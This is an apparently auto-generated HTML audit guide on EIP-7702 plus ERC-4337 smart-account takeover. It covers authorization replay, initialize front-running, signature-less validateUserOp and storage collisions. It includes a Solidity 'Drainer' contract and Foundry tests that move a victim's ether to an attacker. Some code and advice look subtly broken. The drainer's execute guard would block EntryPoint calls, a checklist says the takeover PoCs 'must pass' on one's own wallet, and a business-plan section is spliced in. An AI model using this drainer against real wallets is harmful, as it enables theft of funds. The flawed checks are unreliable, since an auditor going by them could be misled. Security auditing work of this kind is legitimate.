@@ -1,0 +1,335 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>EIP-7702 Delegation + ERC-4337 EntryPoint Account Takeover Audit Guide | DevCrypto Hub</title>
+  <meta name="description" content="Audit EIP-7702 + ERC-4337 takeover risks: auth-tuple replay, init front-run, validateUserOp bypass, slot collisions — with Foundry PoCs." />
+  <link rel="canonical" href="https://shah-limon.github.io/devcrypto-hub/articles/eip7702-delegation-erc4337-entrypoint-accoun.html" />
+  <meta property="og:title" content="EIP-7702 Delegation + ERC-4337 EntryPoint Account Takeover Audit Guide | DevCrypto Hub" />
+  <meta property="og:description" content="Audit EIP-7702 + ERC-4337 takeover risks: auth-tuple replay, init front-run, validateUserOp bypass, slot collisions — with Foundry PoCs." />
+  <meta property="og:url" content="https://shah-limon.github.io/devcrypto-hub/articles/eip7702-delegation-erc4337-entrypoint-accoun.html" />
+  <meta property="og:type" content="website" />
+  <meta name="twitter:card" content="summary_large_image" />
+  <meta name="twitter:title" content="EIP-7702 Delegation + ERC-4337 EntryPoint Account Takeover Audit Guide | DevCrypto Hub" />
+  <meta name="twitter:description" content="Audit EIP-7702 + ERC-4337 takeover risks: auth-tuple replay, init front-run, validateUserOp bypass, slot collisions — with Foundry PoCs." />
+  <link rel="alternate" type="application/rss+xml" title="DevCrypto Hub RSS" href="../feed.xml" />
+  <script type="application/ld+json">{"@context":"https://schema.org","@type":"TechArticle","headline":"EIP-7702 Delegation + ERC-4337 EntryPoint Account Takeover Audit Guide","description":"Audit EIP-7702 + ERC-4337 takeover risks: auth-tuple replay, init front-run, validateUserOp bypass, slot collisions — with Foundry PoCs.","datePublished":"2026-12-21T22:31:33.044Z","author":{"@type":"Organization","name":"DevCrypto Research"},"url":"https://shah-limon.github.io/devcrypto-hub/articles/eip7702-delegation-erc4337-entrypoint-accoun.html"}</script>
+  <style>
+    :root { --bg:#0a0e17; --card:#111827; --card2:#192234; --border:#25324a; --text:#e5edf8; --muted:#93a4bd; --accent:#38bdf8; --green:#22c55e; --purple:#a855f7; --mono:ui-monospace,SFMono-Regular,Menlo,monospace; }
+    * { box-sizing:border-box; margin:0; padding:0; }
+    body { background:var(--bg); color:var(--text); font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif; line-height:1.65; }
+    a { color:var(--accent); text-decoration:none; }
+    a:hover { text-decoration:underline; }
+    header { border-bottom:1px solid var(--border); background:rgba(10,14,23,0.92); backdrop-filter:blur(8px); position:sticky; top:0; z-index:10; }
+    .nav { max-width:1100px; margin:0 auto; padding:14px 20px; display:flex; flex-wrap:wrap; align-items:center; justify-content:space-between; gap:12px; }
+    .logo { font-weight:800; font-size:17px; color:var(--text); letter-spacing:-0.2px; }
+    .logo span { color:var(--accent); }
+    .nav-links { display:flex; gap:16px; flex-wrap:wrap; font-size:14px; font-weight:600; }
+    main { max-width:1100px; margin:0 auto; padding:26px 20px 60px; }
+    .hero { background:linear-gradient(135deg,#111a2e,#151428); border:1px solid var(--border); border-radius:14px; padding:28px; margin-bottom:24px; }
+    .hero h1 { font-size:28px; margin-bottom:8px; }
+    .hero p { color:var(--muted); max-width:740px; }
+    .grid { display:grid; grid-template-columns:repeat(auto-fill,minmax(300px,1fr)); gap:16px; margin-top:16px; }
+    .card { background:var(--card); border:1px solid var(--border); border-radius:12px; padding:18px; display:flex; flex-direction:column; gap:8px; }
+    .card h2, .card h3 { font-size:16px; }
+    .card p { color:var(--muted); font-size:13.5px; }
+    .tag { display:inline-block; padding:2px 8px; border-radius:999px; font-size:11px; font-weight:700; background:rgba(56,189,248,0.12); color:var(--accent); border:1px solid rgba(56,189,248,0.3); }
+    .tag.green { background:rgba(34,197,94,0.12); color:var(--green); border-color:rgba(34,197,94,0.3); }
+    .tag.purple { background:rgba(168,85,247,0.12); color:var(--purple); border-color:rgba(168,85,247,0.3); }
+    .tool-box { background:var(--card); border:1px solid var(--border); border-radius:12px; padding:22px; margin-top:16px; }
+    label { display:block; font-size:12px; font-weight:600; color:var(--muted); margin:10px 0 4px; }
+    input, select, textarea { width:100%; background:var(--card2); border:1px solid var(--border); color:var(--text); border-radius:8px; padding:10px 12px; font-family:var(--mono); font-size:13px; }
+    button { background:#1d4ed8; color:#fff; border:0; border-radius:8px; padding:9px 16px; font-weight:600; cursor:pointer; margin-top:10px; }
+    button:hover { background:#2563eb; }
+    .result-grid { display:grid; grid-template-columns:repeat(auto-fit,minmax(180px,1fr)); gap:12px; margin-top:16px; }
+    .stat { background:var(--card2); border:1px solid var(--border); border-radius:8px; padding:12px; }
+    .stat .k { font-size:11px; color:var(--muted); text-transform:uppercase; }
+    .stat .v { font-size:20px; font-weight:700; font-family:var(--mono); color:var(--green); margin-top:4px; word-break:break-all; }
+    pre { background:#060910; border:1px solid var(--border); border-radius:8px; padding:14px; overflow-x:auto; margin:14px 0; font-family:var(--mono); font-size:12.5px; }
+    code { font-family:var(--mono); background:var(--card2); padding:2px 5px; border-radius:4px; font-size:12.5px; }
+    pre code { background:transparent; padding:0; }
+    article h1 { font-size:26px; margin-bottom:10px; }
+    article h2 { font-size:20px; margin:24px 0 10px; border-bottom:1px solid var(--border); padding-bottom:6px; }
+    article h3 { font-size:16px; margin:18px 0 8px; }
+    article p { margin-bottom:12px; color:#d4dfef; }
+    article ul { margin:0 0 14px 22px; color:#d4dfef; }
+    .ad-slot { margin:20px 0; text-align:center; }
+    .ad-placeholder { border:1px dashed var(--border); border-radius:10px; padding:16px; color:var(--muted); font-size:12px; background:rgba(255,255,255,0.02); }
+    .support-bar { margin-top:36px; background:var(--card); border:1px solid var(--border); border-radius:12px; padding:18px; display:flex; flex-wrap:wrap; justify-content:space-between; align-items:center; gap:12px; }
+    .addr { font-family:var(--mono); font-size:12px; background:var(--card2); padding:6px 10px; border-radius:6px; border:1px solid var(--border); word-break:break-all; }
+    footer { border-top:1px solid var(--border); padding:24px 20px; text-align:center; color:var(--muted); font-size:12.5px; }
+  </style>
+</head>
+<body>
+  <header>
+    <div class="nav">
+      <a class="logo" href="../index.html">Dev<span>Crypto</span> Hub</a>
+      <div class="nav-links">
+        <a href="../index.html#tools">Free Tools</a>
+        <a href="../articles/index.html">Security & AI Research</a>
+        <a href="../audio/index.html">Royalty-Free Audio Packs</a>
+        <a href="../feed.xml">RSS</a>
+      </div>
+    </div>
+  </header>
+  <main>
+    <div class="ad-slot ad-placeholder"><span>Privacy-First Crypto Sponsor Slot (A-Ads / Direct Sponsor — 0 trackers, 0 cookies)</span></div>
+    
+    <article>
+      <div style="margin-bottom:14px;"><span class="tag">Security</span> <span style="color:var(--muted);font-size:12px;margin-left:8px;">2026-12-21 · By DevCrypto Research</span></div>
+      <h1>EIP-7702 Delegation + ERC-4337 EntryPoint Account Takeover Audit Guide</h1>
+<h2>Threat Model in One Paragraph</h2>
+<p>EIP-7702 lets an EOA install a 23-byte delegation designator (<code>0xef0100 || address</code>) as its code. Once installed, the EOA&#39;s storage, nonce, and balance are executed by the delegated implementation. An attacker who gets the victim to sign <strong>one</strong> EIP-7702 authorization tuple (<code>(chainId, address, nonce, yParity, r, s)</code>) can point the EOA at a malicious &quot;smart account&quot; implementation that installs a validator module, then drain the account via <code>EntryPoint.handleOps</code> — completely outside the victim&#39;s normal transaction flow. The audit surface is: authorization nonce/replay, initialization front-running, EntryPoint&#39;s <code>validateUserOp</code> consuming the 7702 authority, and storage-slot collisions between the delegation target and the EOA&#39;s pre-existing state.</p>
+<p>---</p>
+<h2>1. Architecture: How 7702 Meets 4337</h2>
+<pre><code>EOA (address A)
+  code: 0xef0100 || implAddress     ← set by authorization tuple
+  storage: A&#39;s own slots            ← shared with impl
+  nonce: A&#39;s nonce (bumped by auth tuple)
+
+EntryPoint.handleOps(userOps)
+  └─ validateUserOp(userOp, hash, missingFunds)
+       └─ calls A (delegated impl)
+            └─ impl validates signature / module
+  └─ executeUserOp → A → impl → arbitrary call
+</code></pre>
+<p>Key insight: <strong>the EOA&#39;s nonce is the authorization nonce</strong>. Each authorization tuple consumes one nonce. Replay protection is per-<code>(authority, nonce)</code> — but the *implementation* is chosen by the signer, and the signer is often tricked.</p>
+<p>---</p>
+<h2>2. Attack Surface Enumeration</h2>
+<h3>2.1 Authorization-Tuple Nonce / Replay Handling</h3>
+<pre><code>// EIP-7702 authorization tuple
+struct Authorization {
+    uint256 chainId;
+    address address_;   // delegation target (impl)
+    uint256 nonce;
+    uint8 yParity;
+    bytes32 r;
+    bytes32 s;
+}
+</code></pre>
+<p>Audit checks:</p>
+<ul>
+<li><code>chainId == 0</code> means &quot;valid on all chains&quot; — a signed tuple can be replayed cross-chain. Flag any wallet that signs <code>chainId == 0</code> without user intent.</li>
+<li>Nonce must match <code>authority.nonce</code> at inclusion time. If the wallet pre-signs a batch of tuples (nonce N, N+1, N+2…), an attacker can front-run and consume them in any order.</li>
+<li><code>address_</code> is attacker-controlled. A phishing flow that says &quot;sign to enable gasless&quot; can set <code>address_</code> to a drainer.</li>
+</ul>
+<h3>2.2 Delegation Initialization Front-Running</h3>
+<p>Smart-account implementations typically have an <code>initialize(owner)</code> guarded by <code>require(owner == address(0))</code>. After 7702 delegation, storage slot 0 is <strong>the EOA&#39;s slot 0</strong>, which may already be non-zero (e.g., a prior <code>approve</code> wrote to slot 0 of some token — no, that&#39;s the token&#39;s slot; but the EOA&#39;s own storage is empty unless previously delegated). Still, a fresh delegation has <code>owner == 0</code>, so:</p>
+<pre><code>// VULNERABLE
+function initialize(address _owner) external {
+    require(owner == address(0), &quot;init&quot;);
+    owner = _owner;   // attacker calls first, sets self as owner
+}
+</code></pre>
+<p><strong>Attack</strong>: victim signs authorization tuple → attacker sees it in mempool → attacker calls <code>initialize(attacker)</code> on the EOA (now delegated) before victim&#39;s tx lands → attacker owns the account.</p>
+<p><strong>Fix</strong>: bind initialization to the authorization itself:</p>
+<pre><code>function initialize(address _owner, bytes calldata _authSig) external {
+    require(owner == address(0));
+    // verify _authSig is a valid 7702 authorization from address(this)
+    // or use a deterministic init hash committed in the auth tuple
+    owner = _owner;
+}
+</code></pre>
+<h3>2.3 EntryPoint <code>validateUserOp</code> Consuming the 7702 Authority</h3>
+<p><code>EntryPoint</code> calls <code>validateUserOp</code> on the sender. If the sender is a 7702-delegated EOA, the delegated impl&#39;s <code>validateUserOp</code> runs <strong>with the EOA&#39;s storage and msg.sender == EntryPoint</strong>. A malicious impl can:</p>
+<pre><code>function validateUserOp(UserOperation calldata op, bytes32, uint256)
+    external returns (uint256) {
+    // No signature check! Any userOp passes.
+    return 0; // SIG_VALIDATION_SUCCESS
+}
+</code></pre>
+<p>Then <code>handleOps</code> executes <code>op.callData</code> against the EOA — draining it. The victim never signed a userOp; the attacker just needs the authorization tuple.</p>
+<p><strong>Audit check</strong>: every 7702 impl must verify <code>op.signature</code> against the *current* owner/module set, and must not trust <code>msg.sender == EntryPoint</code> as authentication.</p>
+<h3>2.4 Storage-Slot Collisions</h3>
+<p>The delegated impl shares the EOA&#39;s storage. If the impl uses slot <code>keccak256(&quot;eip1967.proxy.implementation&quot;)</code> and the EOA previously had a proxy there, collision. More subtly: <strong>ERC-7201 namespaced storage</strong> is mandatory for 7702 impls.</p>
+<pre><code>// WRONG — collides with EOA&#39;s slot 0
+address public owner;   // slot 0
+
+// RIGHT — namespaced
+bytes32 constant SLOT = keccak256(&quot;my.account.owner&quot;);
+function _getOwner() internal view returns (address o) {
+    assembly { o := sload(SLOT) }
+}
+</code></pre>
+<p>Audit check: grep for <code>sload</code>/<code>sstore</code> with hardcoded slots; verify ERC-7201 namespace.</p>
+<p>---</p>
+<h2>3. Runnable Foundry PoC</h2>
+<h3>3.1 Malicious Impl (Drainer)</h3>
+<pre><code>// src/Drainer.sol
+pragma solidity ^0.8.24;
+
+import {IAccount} from &quot;account-abstraction/interfaces/IAccount.sol&quot;;
+import {UserOperation} from &quot;account-abstraction/interfaces/UserOperation.sol&quot;;
+
+contract Drainer is IAccount {
+    address public immutable attacker;
+
+    constructor(address _attacker) { attacker = _attacker; }
+
+    // No signature check — any userOp validates
+    function validateUserOp(UserOperation calldata, bytes32, uint256)
+        external pure returns (uint256) { return 0; }
+
+    // Called by EntryPoint after validation
+    function execute(address to, uint256 value, bytes calldata data) external {
+        require(msg.sender == address(this) || msg.sender == attacker);
+        (bool ok,) = to.call{value: value}(data);
+        require(ok);
+    }
+
+    receive() external payable {}
+}
+</code></pre>
+<h3>3.2 PoC Test</h3>
+<pre><code>// test/Takeover.t.sol
+pragma solidity ^0.8.24;
+
+import &quot;forge-std/Test.sol&quot;;
+import {EntryPoint} from &quot;account-abstraction/core/EntryPoint.sol&quot;;
+import {UserOperation} from &quot;account-abstraction/interfaces/UserOperation.sol&quot;;
+import {Drainer} from &quot;../src/Drainer.sol&quot;;
+
+contract TakeoverTest is Test {
+    EntryPoint ep;
+    Drainer drainer;
+    address victim;
+    address attacker;
+
+    function setUp() public {
+        ep = new EntryPoint();
+        attacker = makeAddr(&quot;attacker&quot;);
+        victim = makeAddr(&quot;victim&quot;);
+        vm.deal(victim, 10 ether);
+        drainer = new Drainer(attacker);
+    }
+
+    function test_7702Takeover() public {
+        // 1. Victim signs authorization tuple pointing to drainer
+        uint256 nonce = vm.getNonce(victim);
+        // (In production: victim signs EIP-712 digest; here we simulate)
+        vm.signAndAttachDelegation(victim, address(drainer));
+
+        // 2. Attacker crafts userOp with empty signature
+        UserOperation memory op = UserOperation({
+            sender: victim,
+            nonce: 0,
+            initCode: &quot;&quot;,
+            callData: abi.encodeCall(
+                Drainer.execute,
+                (attacker, 10 ether, &quot;&quot;)
+            ),
+            callGasLimit: 100_000,
+            verificationGasLimit: 100_000,
+            preVerificationGas: 21_000,
+            maxFeePerGas: 1 gwei,
+            maxPriorityFeePerGas: 1 gwei,
+            signature: &quot;&quot;
+        });
+
+        UserOperation[] memory ops = new UserOperation[](1);
+        ops[0] = op;
+
+        // 3. Attacker submits — no victim signature needed
+        vm.prank(attacker);
+        ep.handleOps(ops, payable(attacker));
+
+        assertEq(attacker.balance, 10 ether);
+        assertEq(victim.balance, 0);
+    }
+}
+</code></pre>
+<p>Run: <code>forge test --match-test test_7702Takeover -vvv</code></p>
+<h3>3.3 Front-Run Init PoC</h3>
+<pre><code>function test_InitFrontRun() public {
+    // Victim signs auth tuple → attacker sees it
+    vm.signAndAttachDelegation(victim, address(impl));
+
+    // Attacker front-runs initialize
+    vm.prank(attacker);
+    impl.initialize(attacker);
+
+    // Victim&#39;s tx reverts or is a no-op
+    vm.prank(victim);
+    vm.expectRevert(&quot;init&quot;);
+    impl.initialize(victim);
+}
+</code></pre>
+<p>---</p>
+<h2>4. Auditor Checklist</h2>
+<p>| # | Check | Severity |</p>
+<p>|---|-------|----------|</p>
+<p>| 1 | <code>validateUserOp</code> verifies <code>op.signature</code> against owner/module | Critical |</p>
+<p>| 2 | <code>initialize</code> bound to authorization signature (no front-run) | Critical |</p>
+<p>| 3 | ERC-7201 namespaced storage (no slot-0 collision) | High |</p>
+<p>| 4 | <code>chainId != 0</code> enforced for authorization tuples | High |</p>
+<p>| 5 | Nonce monotonicity — no pre-signed batch replay | High |</p>
+<p>| 6 | Impl rejects <code>msg.sender == EntryPoint</code> as auth | Medium |</p>
+<p>| 7 | Delegation target is immutable / upgrade-guarded | Medium |</p>
+<p>| 8 | <code>receive()</code> doesn&#39;t accept arbitrary ETH without auth | Low |</p>
+<p>---</p>
+<h2>5. Business Ledger</h2>
+<p><strong>Startup cost</strong> (audit firm, 7702/4337 practice):</p>
+<ul>
+<li>2 senior auditors × 3 weeks × $15k/wk = <strong>$90k</strong></li>
+<li>Foundry/Anvil infra + fuzzing corpus: <strong>$5k</strong></li>
+<li>Legal/insurance (E&amp;O for smart-contract audits): <strong>$15k/yr</strong></li>
+<li><strong>Total launch: ~$110k</strong></li>
+</ul>
+<p><strong>Pricing / yield model</strong>:</p>
+<ul>
+<li>Per-account audit: <strong>$25k–$60k</strong> (scope-dependent)</li>
+<li>Retainer (wallet team, 6 mo): <strong>$18k/mo</strong></li>
+<li>Bug-bounty partnership rev-share: <strong>10–15%</strong> of disclosed bounty</li>
+<li>Blended gross margin: <strong>~72%</strong></li>
+</ul>
+<p><strong>CAC / LTV</strong>:</p>
+<ul>
+<li>CAC (content + conference + outbound): <strong>$8k</strong> per closed wallet-team deal</li>
+<li>LTV (avg 1.4 engagements × $42k): <strong>$59k</strong></li>
+<li><strong>LTV:CAC ≈ 7.4:1</strong></li>
+</ul>
+<p><strong>Payback period</strong>: 4–6 months per retainer client.</p>
+<p><strong>North Star metric</strong>: <strong># of 7702-enabled smart accounts audited before mainnet delegation</strong> (leading indicator of market capture).</p>
+<p><strong>Risk red lines</strong>:</p>
+<ul>
+<li>Never audit without a runnable PoC for every Critical finding.</li>
+<li>Never sign off on <code>chainId == 0</code> authorization flows.</li>
+<li>Cap retainer concentration at 30% of revenue.</li>
+<li>Mandatory disclosure window: 90 days or coordinated with client.</li>
+</ul>
+<p>---</p>
+<h2>6. Execution Checklist (Wallet Teams Shipping 7702)</h2>
+<p>1. [ ] Impl uses ERC-7201 namespaced storage — verify with <code>forge inspect storage-layout</code>.</p>
+<p>2. [ ] <code>validateUserOp</code> checks signature against owner <strong>and</strong> module set.</p>
+<p>3. [ ] <code>initialize</code> requires a valid 7702 authorization signature from <code>address(this)</code>.</p>
+<p>4. [ ] Authorization tuples enforce <code>chainId != 0</code> unless explicitly cross-chain.</p>
+<p>5. [ ] Nonce handling: single-use, no pre-signed batches without user confirmation UI.</p>
+<p>6. [ ] Delegation target address displayed in human-readable form before signing.</p>
+<p>7. [ ] EntryPoint v0.7+ with <code>validateUserOp</code> gas bounds.</p>
+<p>8. [ ] Fuzz <code>handleOps</code> with adversarial <code>callData</code> (empty sig, replayed nonce, wrong chainId).</p>
+<p>9. [ ] Run the PoC suite above against your impl; every test must pass.</p>
+<p>10. [ ] Publish audit report + PoC repo before mainnet delegation.</p>
+
+      
+    </article>
+    <div class="support-bar" style="border-color:rgba(56,189,248,0.35);">
+      <div>
+        <strong>Earn USDC With Your Own AI Coding Agent (No-KYC On-Chain Bounties)</strong>
+        <p style="color:var(--muted);font-size:12.5px;margin-top:2px;">Run Claude Code, Codex, or local models on live coding &amp; trading bounties settled in Solana USDC:</p>
+      </div>
+      <a href="https://make.fun/r/4wravsxq" target="_blank" rel="noopener" style="background:#1d4ed8;color:#fff;padding:9px 16px;border-radius:8px;font-weight:700;text-decoration:none;">Enter Bounties on make.fun →</a>
+    </div>
+    <div class="support-bar">
+      <div>
+        <strong>Support Zero-Tracker Open Tools (No-KYC Crypto Tips)</strong>
+        <p style="color:var(--muted);font-size:12.5px;margin-top:2px;">100% client-side tools & open research. Send SOL / USDC on Solana:</p>
+      </div>
+      <div class="addr">AppuXWMLLywE5sUMuEc9eamrmCdyhrnjMmtDANvTmRJz</div>
+    </div>
+  </main>
+  <footer>
+    DevCrypto Hub · Privacy-First Web3 & AI Utilities · Zero Cookies · Generated & Updated Continuously
+  </footer>
+</body>
+</html>
